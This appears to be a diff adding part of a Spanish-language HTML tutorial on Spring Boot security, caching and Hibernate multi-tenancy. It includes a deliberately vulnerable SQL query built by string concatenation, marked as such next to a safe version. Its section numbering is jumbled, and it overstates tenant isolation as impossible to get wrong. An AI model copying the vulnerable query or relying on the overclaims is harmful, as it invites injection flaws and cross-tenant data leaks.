+                <strong>Defensa:</strong> Spring Security usa un "Token" único por sesión que debe viajar en cada petición <code>POST</code>.
+            </div>
+            <pre><code>&lt;!-- Thymeleaf lo inyecta automáticamente si usás th:action --&gt;
+&lt;form th:action="@{/pagar}" method="post"&gt;
+    &lt;!-- Spring inyecta oculto: &lt;input type="hidden" name="_csrf" value="..." /&gt; --&gt;
+    &lt;button type="submit"&gt;Pagar&lt;/button&gt;
+&lt;/form&gt;</code></pre>
+
+            <h4>10.3 SQL Injection Hardening</h4>
+            <p>JPA nos protege mediante <strong>PreparedStatements</strong>. El riesgo real está en construir queries nativas "a mano" concatenando strings.</p>
+            <pre><code>// ❌ VULNERABLE (Concatenación)
+@Query(value = "SELECT * FROM users WHERE name = '" + user + "'", nativeQuery = true)
+
+// ✅ SEGURO (Parámetros Nombrados)
+@Query("SELECT u FROM Usuario u WHERE u.nombre = :nombre")
+Usuario findByNombre(@Param("nombre") String nombre);</code></pre>
+
+            <h4>10.4 Password Hardening</h4>
+            <p>Nunca guardes passwords en texto plano ni uses MD5/SHA-1. Usá <strong>BCryptPasswordEncoder</strong>, que maneja el "Salt" y el factor de costo automáticamente para resistir ataques de fuerza bruta.</p>
+        </section>
+
+        <section id="errores">
+            <h2>11. Errores Comunes y Soluciones</h2>
+
+            <div class="alert alert-danger">
+                <strong>LazyInitializationException:</strong> Ocurre al acceder a datos Lazy en la Vista.
+                <br><strong>Solución:</strong> Usar <code>JOIN FETCH</code> en el Repository o cargar los datos en el
+                Service antes de retornar.
+            </div>
+
+            <div class="alert alert-warning">
+                <strong>TypeMismatchException (400 Bad Request):</strong> El usuario envía texto donde va un número.
+                <br><strong>Solución:</strong> Manejar globalmente con <code>@ControllerAdvice</code> y mostrar un
+                mensaje amigable, no el stack trace.
+            </div>
+        </section>
+
+    <section id="performance">
+        <h2>18. Performance & Producción</h2>
+        <ul>
+            <li><strong>Pagination:</strong> Nunca <code>findAll()</code>. Usá <code>Pageable</code> y <code>Slice/Page</code>.</li>
+            <li><strong>MDC Logging:</strong> Identificá cada request con un ID único para tracear errores en segundos.</li>
+            <li><strong>Caching:</strong> <code>@Cacheable</code> con TTL configurado para no inundar la RAM.</li>
+            <li><strong>GZIP:</strong> Comprimí el tráfico. Es así de fácil ganar performance.</li>
+        </ul>
+    </section>
+
+    <section id="cheat-sheet">
+        <h2>19. Cheat Sheet Senior Architect</h2>
+        <table>
+            <thead>
+                <tr>
+                    <th>Escenario</th>
+                    <th>Decisión Técnica</th>
+                    <th>Fundamento</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td>Lectura pesada</td>
+                    <td>Proyección DTO + ReadOnly</td>
+                    <td>Menos memoria, saltea el dirty checking de Hibernate.</td>
+                </tr>
+                <tr>
+                    <td>Carga de Gráfico</td>
+                    <td>Specifications dinámicas</td>
+                    <td>Flexibilidad sin SQL Spaghetti.</td>
+                </tr>
+                <tr>
+                    <td>Proceso Externo</td>
+                    <td>Manejo de Timeouts + @Async</td>
+                    <td>No bloqueamos el pool de Tomcat (Thread Starvation).</td>
+                </tr>
+                <tr>
+                    <td>Relaciones</td>
+                    <td>Lazy por default</td>
+                    <td>Evitamos el impacto de carga innecesaria en la red.</td>
+                </tr>
+            </tbody>
+        </table>
+    </section>
+
+
+    <section id="security-masterclass">
+        <h2>15. Spring Security Masterclass: El Escudo Pro</h2>
+        <p>Spring Security no es solo un login; es un framework de interceptación basado en una <strong>Cadena de Filtros (Filter Chain)</strong> que protege cada rincón de tu arquitectura.</p>
+
+        <div class="alert alert-info">
+            <strong>Arquitectura Core:</strong> Todo gira en torno al <code>SecurityContextHolder</code>. Es un ThreadLocal que guarda quién sos (Authentication) y qué podés hacer (Authorities).
+        </div>
+
+        <h3>14.1 Authentication vs Authorization</h3>
+        <ul>
+            <li><strong>Authentication:</strong> "¿Quién sos?" (Username/Password, OAuth2, JWT).</li>
+            <li><strong>Authorization:</strong> "¿Qué tenés permiso de hacer?" (Roles y Authorities).</li>
+        </ul>
+
+        <h3>14.2 Configuración de Endpoints (SecurityFilterChain)</h3>
+        <p>En Spring Boot 3.x, usamos la configuración basada en beans (lambda DSL).</p>
+        <pre><code>@Configuration
+@EnableWebSecurity
+public class SecurityConfig {
+
+    @Bean
+    public SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
+        http
+            .authorizeHttpRequests(auth -> auth
+                .requestMatchers("/public/**", "/login").permitAll() // Libre acceso
+                .requestMatchers("/admin/**").hasRole("ADMIN")       // Solo Admins
+                .requestMatchers("/pedidos/**").hasAnyRole("USER", "ADMIN")
+                .anyRequest().authenticated()                       // El resto pide login
+            )
+            .formLogin(form -> form
+                .loginPage("/login").permitAll()
+                .defaultSuccessUrl("/home")
+            )
+            .logout(logout -> logout.permitAll());
+            
+        return http.build();
+    }
+}</code></pre>
+
+        <h3>14.3 Seguridad de Métodos (@PreAuthorize)</h3>
+        <p>Para granularidad fina en Controllers o Services. Requiere <code>@EnableMethodSecurity</code> en tu config.</p>
+        <pre><code>@Service
+public class ReporteService {
+
+    // Solo el dueño o un ADMIN puede entrar aquí
+    @PreAuthorize("hasRole('ADMIN') or #idUsuario == authentication.principal.id")
+    public void generarReportePersonal(Long idUsuario) { ... }
+}</code></pre>
+        <p><strong>Senior Tip:</strong> Poné la seguridad lo más cerca posible del dato (Service layer) para evitar "leaks" si alguien llama al método desde otro lugar que no sea el Controller.</p>
+
+        <h3>14.4 Integración con Thymeleaf (UI Security)</h3>
+        <p>Necesitás la dependencia <code>thymeleaf-extras-springsecurity6</code>. Esto permite ocultar/mostrar elementos según el usuario.</p>
+        <pre><code>&lt;!-- Solo se muestra si el usuario es ADMIN --&gt;
+&lt;div sec:authorize="hasRole('ADMIN')"&gt;
+    &lt;a th:href="@{/admin/panoptico}"&gt;Panel de Control&lt;/a&gt;
+&lt;/div&gt;
+
+&lt;!-- Mostrar nombre del usuario logueado --&gt;
+&lt;p&gt;Bienvenido, &lt;span sec:authentication="name"&gt;Usuario&lt;/span&gt;&lt;/p&gt;
+
+&lt;!-- Solo si NO está logueado --&gt;
+&lt;div sec:authorize="isAnonymous()"&gt;
+    &lt;a th:href="@{/login}"&gt;Ingresar&lt;/a&gt;
+&lt;/div&gt;</code></pre>
+
+        <h3>14.5 Roles vs Authorities: La Verdad Técnica</h3>
+        <p>En Spring Security, un <strong>Role</strong> es simplemente una **Authority** que empieza con el prefijo <code>ROLE_</code>.</p>
+        <div class="alert alert-warning">
+            <strong>Diferencia Operativa:</strong><br>
+            - <code>hasRole('ADMIN')</code> busca <code>ROLE_ADMIN</code> en la lista de permisos.<br>
+            - <code>hasAuthority('EDIT_PRODUCT')</code> busca el permiso exacto sin prefijos.<br>
+            <strong>Recomendación:</strong> Usá Roles para niveles jerárquicos (USER, ADMIN) y Authorities para permisos granulares (READ, WRITE) si tu app escala.
+        </div>
+    </section>
+
+    <section id="caching-masterclass">
+        <h2>16. Caching Masterclass: Velocidad de Rayo</h2>
+        <p>Como arquitecto, sabés que <strong>la query más rápida es la que no se hace</strong>. La abstracción de caché de Spring permite "memorizar" resultados de métodos pesados para evitar accesos repetitivos a la DB o APIs externas.</p>
+
+        <div class="alert alert-info">
+            <strong>Teoría (Memoización):</strong> Spring intercepta la llamada al método. Si la "llave" (parámetros) ya existe en el almacén de caché, devuelve el resultado guardado sin ejecutar el cuerpo del método.
+        </div>
+
+        <h3>15.1 El Trío Dinámico del Caché</h3>
+        <table>
+            <thead>
+                <tr>
+                    <th>Anotación</th>
+                    <th>Comportamiento</th>
+                    <th>Uso Ideal</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td><code>@Cacheable</code></td>
+                    <td>Busca en caché. Si no está, ejecuta y guarda.</td>
+                    <td>Lecturas pesadas (Reportes, Catálogos).</td>
+                </tr>
+                <tr>
+                    <td><code>@CachePut</code></td>
+                    <td><strong>Siempre</strong> ejecuta el método y actualiza la caché.</td>
+                    <td>Actualizar una entidad en DB y caché a la vez.</td>
+                </tr>
+                <tr>
+                    <td><code>@CacheEvict</code></td>
+                    <td>Elimina una o todas las entradas de la caché.</td>
+                    <td>Invalidar caché después de borrar o editar.</td>
+                </tr>
+            </tbody>
+        </table>
+
+        <h3>15.2 Ejemplo Práctico: Catálogo de Productos</h3>
+        <pre><code>@Service
+@CacheConfig(cacheNames = "productos") // Configuración compartida
+public class ProductoService {
+
+    // Se guarda con la llave 'id'
+    @Cacheable(key = "#id")
+    public Producto getById(Long id) {
+        // Simulamos proceso pesado (DB, API)
+        Thread.sleep(2000); 
+        return repo.findById(id).orElseThrow();
+    }
+
+    // Al editar, actualizamos la caché para que no quede obsoleta
+    @CachePut(key = "#p.id")
+    public Producto actualizar(Producto p) {
+        return repo.save(p);
+    }
+
+    // Al borrar, limpiamos la entrada
+    @CacheEvict(key = "#id")
+    public void eliminar(Long id) {
+        repo.deleteById(id);
+    }
+}</code></pre>
+
+        <h3>15.3 Control Fino: Llaves y Condiciones</h3>
+        <p>No todo se debe cachear. Podés usar SpEL para decidir qué entra a la caché.</p>
+        <pre><code>// Cachear solo si el precio es mayor a 1000
+@Cacheable(value = "premium", condition = "#precio > 1000")
+public List&lt;Producto&gt; getPremium(Double precio) { ... }
+
+// No cachear si el resultado es nulo (unless)
+@Cacheable(value = "users", unless = "#result == null")
+public User find(String email) { ... }</code></pre>
+
+        <div class="alert alert-danger">
+            <strong>Trampa Senior (Self-Invocation):</strong> Al igual que con <code>@Transactional</code>, si un método de la misma clase llama a otro método anotado con <code>@Cacheable</code>, <strong>el caché NO funcionará</strong>. Esto es porque Spring usa AOP (Proxies) y la llamada interna saltea el Proxy interceptor.
+        </div>
+
+        <h3>15.4 Proveedores de Caché</h3>
+        <p>Spring provee una abstracción, pero necesitás una implementación real para producción:</p>
+        <ul>
+            <li><strong>Caffeine:</strong> Caché local ultra rápida en memoria (ideal para una sola instancia).</li>
+            <li><strong>Redis:</strong> Caché distribuido (indispensable para microservicios o clusters).</li>
+            <li><strong>Ehcache:</strong> Clásico, muy configurable y robusto.</li>
+        </ul>
+    </section>
+
+    <section id="multi-tenant">
+        <h2>20. Multi-tenancy Masterclass: Arquitectura SaaS</h2>
+        <p>Una arquitectura <strong>Multi-tenant</strong> permite que una sola instancia de tu aplicación sirva a múltiples empresas (tenants), garantizando que los datos de la Empresa A sean invisibles para la Empresa B.</p>
+
+        <div class="alert alert-info">
+            <strong>Estrategias Principales:</strong>
+            <ul>
+                <li><strong>Database per Tenant:</strong> Máxima aislación, costo altísimo (cada empresa una DB).</li>
+                <li><strong>Schema per Tenant:</strong> Una sola DB, pero esquemas de Postgres/Oracle distintos.</li>
+                <li><strong>Discriminator Column (Shared Schema):</strong> Una sola DB, una sola tabla. Filtramos por <code>tenant_id</code>. Es la más rentable y fácil de escalar en Spring MVC.</li>
+            </ul>
+        </div>
+
+        <h3>20.1 El Contexto del Tenant (ThreadLocal)</h3>
+        <p>Necesitamos que la aplicación "recuerde" qué empresa está operando durante toda la ejecución del hilo (request).</p>
+        <pre><code>public class TenantContext {
+    private static final ThreadLocal&lt;String&gt; currentTenant = new ThreadLocal&lt;&gt;();
+
+    public static void setTenantId(String tenantId) {
+        currentTenant.set(tenantId);
+    }
+
+    public static String getTenantId() {
+        return currentTenant.get();
+    }
+
+    public static void clear() {
+        currentTenant.remove();
+    }
+}</code></pre>
+
+        <h3>20.2 Identificación: De SecurityContext al TenantContext</h3>
+        <p>Si ya usás **Spring Security**, no tenés que pedir el ID en cada método. Lo extraemos una sola vez en un Interceptor y lo dejamos listo para Hibernate.</p>
+        <pre><code>@Component
+public class TenantInterceptor implements HandlerInterceptor {
+    @Override
+    public boolean preHandle(HttpServletRequest request, HttpServletResponse response, Object handler) {
+        Authentication auth = SecurityContextHolder.getContext().getAuthentication();
+        
+        if (auth != null && auth.getPrincipal() instanceof CustomUserDetails user) {
+            // Extraemos el idEmpresa del perfil logueado
+            TenantContext.setTenantId(String.valueOf(user.getIdEmpresa()));
+        }
+        return true;
+    }
+
+    @Override
+    public void afterCompletion(HttpServletRequest request, HttpServletResponse response, Object handler, Exception ex) {
+        TenantContext.clear(); // Vital para el Pool de Hilos
+    }
+}</code></pre>
+
+        <h3>20.3 La Entidad Protegida: Uso de @TenantId</h3>
+        <p>En tu entidad (ej: <code>Mensaje</code>, <code>Pedido</code>, <code>Producto</code>), simplemente agregás el campo y lo anotás. **Importante:** Hibernate se encargará de llenar este campo solo cuando guardes, basándose en lo que diga el Resolver.</p>
+        
+        <pre><code>@Entity
+public class Pedido {
+    @Id @GeneratedValue
+    private Long id;
+    
+    private String descripcion;
+
+    @TenantId 
+    @Column(name = "empresa_id")
+    private String empresaId; // <-- No hace falta hacer setter de esto al crear el pedido!
+}</code></pre>
+
+        <h3>20.4 El Resolver: El Motor Invisible</h3>
+        <p>¿Cuándo se usa el <code>CurrentTenantIdentifierResolver</code>? **¡NUNCA lo llamás vos!** Es Hibernate quien lo invoca internamente en dos momentos clave:</p>
+        <ul>
+            <li><strong>Al Guardar (persist):</strong> Hibernate llama al resolver para saber qué ID poner en la columna <code>empresa_id</code>.</li>
+            <li><strong>Al Consultar (select):</strong> Hibernate llama al resolver para armar el <code>WHERE</code> automático.</li>
+        </ul>
+
+        <pre><code>@Component
+public class SchemaTenantIdentifierResolver implements CurrentTenantIdentifierResolver, HibernatePropertiesCustomizer {
+
+    @Override
+    public String resolveCurrentTenantIdentifier() {
+        // Hibernate nos pregunta: "¿A qué empresa pertenece el hilo actual?"
+        return TenantContext.getTenantId(); 
+    }
+    // ... resto de la config
+}</code></pre>
+
+        <h3>20.5 Transformación SQL: El "Antes y Después"</h3>
+        <p>Veamos cómo Hibernate transforma tu código limpio en SQL seguro para múltiples empresas:</p>
+
+        <table>
+            <thead>
+                <tr>
+                    <th>Código Java / JPQL</th>
+                    <th>SQL Generado por Hibernate</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td><code>repo.findAll()</code></td>
+                    <td><code>SELECT * FROM pedido p WHERE p.empresa_id = 'EMPRESA_LOGUEADA'</code></td>
+                </tr>
+                <tr>
+                    <td><code>@Query("SELECT p FROM Pedido p WHERE p.estado = 'PENDIENTE'")</code></td>
+                    <td><code>SELECT * FROM pedido p WHERE p.estado = 'PENDIENTE' AND p.empresa_id = 'EMPRESA_LOGUEADA'</code></td>
+                </tr>
+                <tr>
+                    <td><code>entityManager.find(Pedido.class, 45L)</code></td>
+                    <td><code>SELECT * FROM pedido p WHERE p.id = 45 AND p.empresa_id = 'EMPRESA_LOGUEADA'</code></td>
+                </tr>
+            </tbody>
+        </table>
+
+        <div class="alert alert-info">
+            <strong>¿Ves la magia?</strong> Aunque te olvides de filtrar por empresa en tu query personalizada, Hibernate le agrega el filtro al final. Esto garantiza que un usuario de la Empresa A jamás pueda ver el Pedido 45 si pertenece a la Empresa B.
+        </div>
+
+        <h3>20.7 El Ciclo de Vida del Tenant</h3>
+        <p>Para que esto funcione en tu app, el flujo es:</p>
+        <ol>
+            <li><strong>Login:</strong> El usuario se loguea.</li>
+            <li><strong>Interceptor:</strong> En cada request, el interceptor reconoce al usuario y setea el <code>TenantContext</code>.</li>
+            <li><strong>Operación:</strong> Tu Service llama a <code>pedidoRepo.save(nuevoPedido)</code>.</li>
+            <li><strong>Persistencia:</strong> Hibernate pregunta al Resolver "¿Qué empresa es?", este responde "Empresa X", y Hibernate guarda el pedido con <code>empresa_id = 'Empresa X'</code> automáticamente.</li>
+        </ol>
+
+        <h3>20.5 Configuración application.properties</h3>
+        <p>Si usás el formato clásico de propiedades, la configuración para la estrategia **DISCRIMINATOR** queda así:</p>
+        <pre><code># Multi-tenancy en application.properties
+spring.jpa.properties.hibernate.multiTenancy=DISCRIMINATOR
+spring.jpa.properties.hibernate.tenant_identifier_column_name=empresa_id</code></pre>
+
+        <h3>20.6 Refactorización: Del Caos Manual al Orden de Hibernate</h3>
+        <p>Tu flujo actual de chequear el <code>SecurityContextHolder</code> en cada request para filtrar es propenso a errores (te podés olvidar de un filtro en una query complicada). Con esta arquitectura lográs lo siguiente:</p>
+
+        <div class="row">
+            <div class="col-md-6">
+                <div class="card p-3" style="background: #2a1a1a; border: 1px solid #ff4444;">
+                    <h6>🚨 Antes (Junior/Manual)</h6>
+                    <p>En cada Service o Repository tenías que hacer:</p>
+                    <pre><code>Long id = user.getEmpresaId();
+return repo.findByEmpresaId(id); // Boilerplate</code></pre>
+                    <p><small>Peligro: Si te olvidás de pasar el ID, ¡filtrás datos de otra empresa!</small></p>
+                </div>
+            </div>
+            <div class="col-md-6">
+                <div class="card p-3" style="background: #1a2a1a; border: 1px solid #44ff44;">
+                    <h6>✅ Ahora (Senior/Automático)</h6>
+                    <p>Solo hacés el repo estándar:</p>
+                    <pre><code>// Hibernate le clava el WHERE 
+// automáticamente por debajo
+return repo.findAll();</code></pre>
+                    <p><small>Seguridad: El aislamiento es a nivel de Driver/Hibernate. Imposible equivocarse.</small></p>
+                </div>
+            </div>
+        </div>
+
+        <div class="alert alert-success mt-3">
+            <strong>Checklist de Refactorización:</strong>
+            <ol>
+                <li>Modificá tu <code>UserDetails</code> para que guarde el <code>idEmpresa</code>.</li>
+                <li>Registrá el <code>TenantInterceptor</code> en tu <code>WebMvcConfigurer</code>.</li>
+                <li>Implementá el <code>SchemaTenantIdentifierResolver</code>.</li>
+                <li>Anotá tus entidades con <code>@TenantId</code>.</li>
+                <li><strong>Grito de Victoria:</strong> Borrá todos los métodos <code>findByEmpresaId</code> que ya no necesites.</li>
+            </ol>
+        </div>
+    </section>
+
+    <footer style="margin-top: 50px; border-top: 1px solid #ddd; padding-top: 20px; color: #777; font-size: 0.8rem;">
+        <p>Documentación Maestra Complementada | 2026 - Ingeniero de Software Elite. Basado en Spring Boot 3.x y Java 21.</p>
+    </footer>
+
+    </main>
+
+</body>
+</html>
